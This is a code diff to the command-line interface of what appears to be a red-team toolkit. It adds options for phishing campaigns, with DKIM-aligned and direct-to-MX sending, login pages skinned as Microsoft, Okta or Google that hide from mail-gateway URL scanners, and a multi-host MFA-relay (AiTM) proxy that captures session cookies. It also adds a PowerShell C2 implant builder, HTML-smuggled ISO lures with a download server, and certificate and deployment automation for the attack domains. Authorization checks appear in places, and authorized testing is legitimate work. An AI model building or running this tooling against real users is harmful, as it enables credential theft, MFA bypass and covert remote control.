@@ -8,6 +8,7 @@ from __future__ import annotations
 
 import argparse
 import json
+import os
 import sys
 from pathlib import Path
 from typing import Any
@@ -292,8 +293,16 @@ def cmd_phish_preview(args) -> int:
     scope = _scope(args)
     store = _store(args)
     written = preview_campaign(store, scope, args.name, base_url=args.base_url,
-                                 out_dir=args.out_dir, limit=args.limit)
+                                 out_dir=args.out_dir, limit=args.limit,
+                               sender_domain=getattr(args, "sender_domain", "") or None)
     print("\n".join(str(p) for p in written))
+    return 0
+
+
+def cmd_mail_check(args) -> int:
+    from .net.mailcheck import check_sender_domain
+    _j(check_sender_domain(args.domain, selector=args.selector or "",
+                           dkim_domain=args.dkim_domain or ""))
     return 0
 
 
@@ -303,20 +312,31 @@ def cmd_phish_send(args) -> int:
     from .phish.sender import send_campaign
     scope = _scope(args)
     store = _store(args)
+    smtp_password = args.smtp_password or ""
+    if getattr(args, "smtp_password_env", ""):
+        smtp_password = os.environ.get(args.smtp_password_env, "")
+        if not smtp_password:
+            raise SystemExit(f"environment variable {args.smtp_password_env} is not set")
     smtp_cfg = {
         "host": args.smtp_host, "port": args.smtp_port, "user": args.smtp_user or "",
-        "password": args.smtp_password or "", "security": args.smtp_security,
+        "password": smtp_password, "security": args.smtp_security,
         "helo": args.helo or "",
     }
+    # DKIM d= defaults to the sender/From domain so DMARC alignment holds.
+    dkim_domain = (args.dkim_domain or getattr(args, "sender_domain", "") or ""
+                   or ((args.mail_from or "").rsplit("@", 1)[-1] if args.mail_from else ""))
     dkim = None
     if args.dkim_key:
         pem = Path(args.dkim_key).read_bytes()
-        dkim = DKIMSigner(domain=args.dkim_domain, selector=args.dkim_selector, private_key_pem=pem)
+        dkim = DKIMSigner(domain=dkim_domain, selector=args.dkim_selector, private_key_pem=pem)
     result = send_campaign(
         store, scope, args.name, smtp=SmtpConfig.from_dict(smtp_cfg),
         authorization=args.authorization or "", base_url=args.base_url, dkim=dkim,
         dry_run=not args.live, limit=args.limit,
         mail_from=args.mail_from or None, reply_to=args.reply_to or "",
+        sender_domain=getattr(args, "sender_domain", "") or None,
+        direct_mx=bool(getattr(args, "direct_mx", False)),
+        strict_mail=bool(getattr(args, "strict_mail", False)),
     )
     _j(result)
     return 0
@@ -336,13 +356,20 @@ def cmd_phish_links(args) -> int:
 def cmd_landing_serve(args) -> int:
     from .phish.landing import Landing, LandingConfig
     store = _store(args)
+    certfile, keyfile = args.cert or "", args.key or ""
+    if certfile.startswith("auto:"):
+        from .infra.acme import resolve_cert
+        certfile, keyfile = resolve_cert(certfile)
     cfg = LandingConfig(
         campaign=args.campaign, engagement=getattr(args, "engagement", "") or "",
         host=args.host, port=args.port,
         external_base=args.base_url or "", brand=args.brand, product=args.product,
         theme=args.theme, mode=args.mode, redirect_after=args.redirect_after or "",
         education_url=args.education_url or "", accent=args.accent,
-        certfile=args.cert or "", keyfile=args.key or "",
+        certfile=certfile, keyfile=keyfile,
+        trust_proxy=bool(getattr(args, "trust_proxy", False)),
+        block_scanners=bool(getattr(args, "block_scanners", False)),
+        idp=getattr(args, "idp", "generic") or "generic",
         document={"name": args.doc_name, "title": args.doc_title,
                   "intro": args.doc_intro, "body": args.doc_body, "owner": args.doc_owner},
     )
@@ -364,7 +391,7 @@ def cmd_aitm_cert(args) -> int:
 
 
 def cmd_aitm_serve(args) -> int:
-    from .aitm.proxy import Proxy, ProxyConfig, ensure_cert
+    from .aitm.proxy import Proxy, ProxyConfig, ensure_cert, parse_host_map
     # Fail closed: no RoE scope or no matching authorization => no proxy.
     scope = _scope(args)
     scope.check_live_authorization(args.authorization or "")
@@ -373,15 +400,28 @@ def cmd_aitm_serve(args) -> int:
     if not upstream_host:
         raise SystemExit("--upstream must include a hostname")
     scope.check_host(upstream_host)
+    host_map = parse_host_map(getattr(args, "upstream_map", "") or "")
+    for mapped_upstream in host_map.values():
+        mapped_host = urllib_host(mapped_upstream)
+        if not mapped_host:
+            raise SystemExit(f"--upstream-map entry has no hostname: {mapped_upstream!r}")
+        scope.check_host(mapped_host)
     certfile, keyfile = args.cert or "", args.key or ""
+    if certfile.startswith("auto:"):
+        from .infra.acme import resolve_cert
+        certfile, keyfile = resolve_cert(certfile)
     if args.gen_cert:
-        certfile, keyfile = ensure_cert(urllib_host(args.public_base) or "localhost", args.gen_cert)
+        pub_hosts = sorted(host_map) + [urllib_host(args.public_base) or "localhost"]
+        certfile, keyfile = ensure_cert(pub_hosts, args.gen_cert)
     store = _store(args)
     cfg = ProxyConfig(upstream=args.upstream, public_base=args.public_base,
                       listen_host=args.host, listen_port=args.port,
                       engagement=args.engagement or "", campaign=args.campaign or "",
                       certfile=certfile, keyfile=keyfile,
-                      upstream_verify=not args.no_verify_upstream)
+                      upstream_verify=not args.no_verify_upstream,
+                      host_map=host_map,
+                      trust_proxy=bool(getattr(args, "trust_proxy", False)),
+                      behind_proxy=bool(getattr(args, "behind_proxy", False)))
     proxy = Proxy(cfg, store)
     print(f"aitm proxy http://{args.host}:{args.port} -> {args.upstream}", file=sys.stderr)
     try:
@@ -419,7 +459,8 @@ def cmd_aitm_replay(args) -> int:
         data = json.loads(cap["data"] or "{}")
         cookies = data.get("cookies") or {}
         if isinstance(cookies, dict) and cookies:
-            proxy.jars[cap["remote_ip"]] = dict(cookies)
+            jar_key = cap.get("token") or data.get("jar") or cap["remote_ip"]
+            proxy.jars[jar_key] = dict(cookies)
     if args.ip:
         _j(proxy.replay_report(args.ip))
     else:
@@ -432,9 +473,14 @@ def cmd_c2_serve(args) -> int:
     from .c2.protocol import psk_from
     from .c2.server import C2
     store = _store(args)
+    certfile, keyfile = args.cert or "", args.key or ""
+    if certfile.startswith("auto:"):
+        from .infra.acme import resolve_cert
+        certfile, keyfile = resolve_cert(certfile)
     c2 = C2(store, psk_from(args.psk), engagement=args.engagement or "",
             interval=args.interval, host=args.host, port=args.port,
-            certfile=args.cert or "", keyfile=args.key or "")
+            certfile=certfile, keyfile=keyfile,
+            trust_proxy=bool(getattr(args, "trust_proxy", False)))
     print(f"c2 listening on {args.host}:{args.port}", file=sys.stderr)
     try:
         c2.serve_forever()
@@ -504,12 +550,44 @@ def cmd_beacon(args) -> int:
     return 0
 
 
+def cmd_beacon_ps(args) -> int:
+    from .c2.protocol import psk_from
+    from .c2.psbeacon import write_ps_beacon
+    psk = os.environ.get(args.psk_env, "") if getattr(args, "psk_env", "") else args.psk
+    if not psk:
+        raise SystemExit(f"environment variable {args.psk_env} is not set")
+    kill_hours = args.kill_hours
+    out = write_ps_beacon(args.out, args.url, psk_from(psk), interval=args.interval,
+                          jitter=args.jitter, kill_hours=kill_hours,
+                          state_path=args.state or "")
+    _j({"beacon_ps1": str(out), "url": args.url, "interval": args.interval})
+    return 0
+
+
 # --------------------------------------------------------------------------- lures / dkim / infra
 def cmd_lures_build(args) -> int:
     from .lures.gen import build_bundle
+    beacon_psk = None
+    if getattr(args, "psk_env", ""):
+        beacon_psk = os.environ.get(args.psk_env, "")
+        if not beacon_psk:
+            raise SystemExit(f"environment variable {args.psk_env} is not set")
+    elif getattr(args, "psk", ""):
+        beacon_psk = args.psk
     result = build_bundle(args.out_dir, stager_url=args.stager_url, host=args.host,
-                          decoy_title=args.title)
+                          decoy_title=args.title, beacon_psk=beacon_psk,
+                          c2_url=getattr(args, "c2_url", "") or None,
+                          html_smuggle=bool(getattr(args, "html_smuggle", False)))
     _j(result)
+    return 0
+
+
+def cmd_lures_serve(args) -> int:
+    from .lures.gen import serve_dir
+    try:
+        serve_dir(args.dir, host=args.host, port=args.port)
+    except KeyboardInterrupt:
+        pass
     return 0
 
 
@@ -550,6 +628,25 @@ def cmd_infra_health(args) -> int:
     _j(health_report(args.domain, landing_domain=args.landing_domain or "",
                      c2_domain=args.c2_domain or "", landing_port=args.landing_port,
                      c2_port=args.c2_port))
+    return 0
+
+
+def cmd_infra_certify(args) -> int:
+    from .infra.acme import obtain_cert
+    _j(obtain_cert(args.domain, args.email or "", method=args.method,
+                   dns_plugin=args.dns_plugin or ""))
+    return 0
+
+
+def cmd_infra_deploy(args) -> int:
+    from .infra.provision import make_plan, write_deploy
+    scope = _scope(args) if args.scope else None
+    plan = make_plan(args.domain, host_ip=args.ip or "", selector=args.selector, scope=scope)
+    files = write_deploy(plan, args.out_dir, landing_domain=args.landing_domain or "",
+                         aitm_domain=args.aitm_domain or "", c2_domain=args.c2_domain or "",
+                         email=args.email or "", campaign=args.campaign or "",
+                         upstream=args.upstream or "")
+    _j({"domain": args.domain, "files": files})
     return 0
 
 
@@ -659,6 +756,9 @@ def build_parser() -> argparse.ArgumentParser:
         w = phsp.add_parser(name, **kw); w.set_defaults(func=fn); return w
     w = phadd("preview", cmd_phish_preview); w.add_argument("name"); w.add_argument("--out-dir", required=True)
     w.add_argument("--base-url", default="http://127.0.0.1:8080"); w.add_argument("--limit", type=int, default=5)
+    w.add_argument("--sender-domain", default="")
+    mc = add("mail-check", cmd_mail_check, help="sender-domain SPF/DMARC/DKIM preflight")
+    mc.add_argument("domain"); mc.add_argument("--selector", default=""); mc.add_argument("--dkim-domain", default="")
     w = phadd("send", cmd_phish_send, help="dry-run unless --live + --authorization matches the RoE")
     w.add_argument("name"); w.add_argument("--base-url", default="http://127.0.0.1:8080")
     w.add_argument("--smtp-host", default="127.0.0.1"); w.add_argument("--smtp-port", type=int, default=25)
@@ -667,6 +767,10 @@ def build_parser() -> argparse.ArgumentParser:
     w.add_argument("--helo"); w.add_argument("--mail-from"); w.add_argument("--reply-to")
     w.add_argument("--authorization"); w.add_argument("--live", action="store_true", help="actually deliver (requires matching --authorization)")
     w.add_argument("--limit", type=int, default=0)
+    w.add_argument("--sender-domain", default="", help="operator domain for From/DKIM alignment (required for live sends unless --dkim-domain/--mail-from set)")
+    w.add_argument("--direct-mx", action="store_true", help="deliver direct to recipient MX:25 instead of the configured relay")
+    w.add_argument("--strict-mail", action="store_true", help="abort live send if sender-domain preflight reports issues")
+    w.add_argument("--smtp-password-env", default="", help="env var holding the relay password")
     w.add_argument("--dkim-key"); w.add_argument("--dkim-domain", default=""); w.add_argument("--dkim-selector", default="segf1")
     w = phadd("links", cmd_phish_links); w.add_argument("name"); w.add_argument("--base-url", required=True); w.add_argument("--out", required=True)
 
@@ -680,6 +784,9 @@ def build_parser() -> argparse.ArgumentParser:
     x.add_argument("--accent", default="#0f6cbd"); x.add_argument("--cert"); x.add_argument("--key")
     x.add_argument("--doc-name", default="Shared document.pdf"); x.add_argument("--doc-title", default="Document preview")
     x.add_argument("--doc-intro", default=""); x.add_argument("--doc-body", default=""); x.add_argument("--doc-owner", default="Project Office")
+    x.add_argument("--trust-proxy", action="store_true", help="honour X-Forwarded-For (Caddy/nginx in front)")
+    x.add_argument("--block-scanners", action="store_true", help="serve benign 404 to mail-gateway URL scanners")
+    x.add_argument("--idp", default="generic", choices=["generic", "microsoft", "okta", "google"], help="IdP skin preset")
 
     # aitm
     ap = sub.add_parser("aitm", help="AiTM MFA relay")
@@ -692,6 +799,9 @@ def build_parser() -> argparse.ArgumentParser:
     v.add_argument("--host", default="0.0.0.0"); v.add_argument("--port", type=int, default=8443)
     v.add_argument("--engagement"); v.add_argument("--campaign"); v.add_argument("--cert"); v.add_argument("--key")
     v.add_argument("--gen-cert"); v.add_argument("--no-verify-upstream", action="store_true")
+    v.add_argument("--upstream-map", default="", help="public=upstream,... for multi-host IdPs (M365/Okta)")
+    v.add_argument("--trust-proxy", action="store_true", help="honour X-Forwarded-For (Caddy in front)")
+    v.add_argument("--behind-proxy", action="store_true", help="Caddy/nginx terminates LE TLS in front; no local cert needed")
     v.add_argument("--authorization", required=True, help="RoE reference; --scope is also required (root option, before the subcommand)")
     v = aadd("replay", cmd_aitm_replay)
     v.add_argument("--upstream", default="https://login.microsoftonline.com"); v.add_argument("--public-base", default="http://127.0.0.1:8443")
@@ -706,6 +816,7 @@ def build_parser() -> argparse.ArgumentParser:
     u.add_argument("--psk", required=True); u.add_argument("--engagement"); u.add_argument("--host", default="0.0.0.0")
     u.add_argument("--port", type=int, default=9443); u.add_argument("--interval", type=float, default=60)
     u.add_argument("--cert"); u.add_argument("--key")
+    u.add_argument("--trust-proxy", action="store_true", help="honour X-Forwarded-For (Caddy in front)")
     u = c2add("dns-serve", cmd_c2_dns_serve)
     u.add_argument("--psk", required=True); u.add_argument("--engagement"); u.add_argument("--bind", default="0.0.0.0")
     u.add_argument("--port", type=int, default=53); u.add_argument("--interval", type=float, default=60)
@@ -721,6 +832,13 @@ def build_parser() -> argparse.ArgumentParser:
     x.add_argument("--kill-hours", type=float, default=0); x.add_argument("--state", default="")
     x.add_argument("--insecure", action="store_true"); x.add_argument("--once", action="store_true")
 
+    bp = add("beacon-ps", cmd_beacon_ps, help="build the native PowerShell implant (.ps1)")
+    bp.add_argument("--url", required=True, help="C2 base URL, e.g. https://cdn.example")
+    bp.add_argument("--psk", default=""); bp.add_argument("--psk-env", default="")
+    bp.add_argument("--out", required=True)
+    bp.add_argument("--interval", type=float, default=60); bp.add_argument("--jitter", type=float, default=0.35)
+    bp.add_argument("--kill-hours", type=float, default=0); bp.add_argument("--state", default="")
+
     # lures
     lp = sub.add_parser("lures", help="lure artefacts")
     lsp = lp.add_subparsers(dest="lures_cmd")
@@ -728,7 +846,11 @@ def build_parser() -> argparse.ArgumentParser:
         t = lsp.add_parser(name, **kw); t.set_defaults(func=fn); return t
     t = ladd("build", cmd_lures_build); t.add_argument("--out-dir", required=True); t.add_argument("--stager-url", required=True)
     t.add_argument("--host", default="files.example"); t.add_argument("--title", default="Invoice INV-2041")
+    t.add_argument("--c2-url", default=""); t.add_argument("--psk", default=""); t.add_argument("--psk-env", default="")
+    t.add_argument("--html-smuggle", action="store_true", help="also build single-file HTML smuggle carrying the ISO")
     t = ladd("stager", cmd_lures_stager); t.add_argument("url"); t.add_argument("--vbs", action="store_true"); t.add_argument("--amsi", action="store_true")
+    t = ladd("serve", cmd_lures_serve, help="host a built bundle for cradle downloads"); t.add_argument("--dir", required=True)
+    t.add_argument("--host", default="0.0.0.0"); t.add_argument("--port", type=int, default=8088)
 
     # dkim
     dp = sub.add_parser("dkim", help="DKIM keys")
@@ -749,6 +871,14 @@ def build_parser() -> argparse.ArgumentParser:
     q = iadd("health", cmd_infra_health); q.add_argument("domain")
     q.add_argument("--landing-domain"); q.add_argument("--c2-domain")
     q.add_argument("--landing-port", type=int, default=8080); q.add_argument("--c2-port", type=int, default=9443)
+    q = iadd("certify", cmd_infra_certify, help="obtain a Let's Encrypt cert via certbot (on the VPS)")
+    q.add_argument("domain"); q.add_argument("--email", default="")
+    q.add_argument("--method", default="standalone", choices=["standalone", "webroot", "dns"])
+    q.add_argument("--dns-plugin", default="")
+    q = iadd("deploy", cmd_infra_deploy, help="write Caddyfile + systemd units + install/teardown scripts")
+    q.add_argument("domain"); q.add_argument("--ip", default=""); q.add_argument("--selector", default="segf1")
+    q.add_argument("--out-dir", required=True); q.add_argument("--landing-domain"); q.add_argument("--aitm-domain")
+    q.add_argument("--c2-domain"); q.add_argument("--email"); q.add_argument("--campaign"); q.add_argument("--upstream", default="")
 
     # report / stats
     x = add("report", cmd_report, help="generate an engagement report")
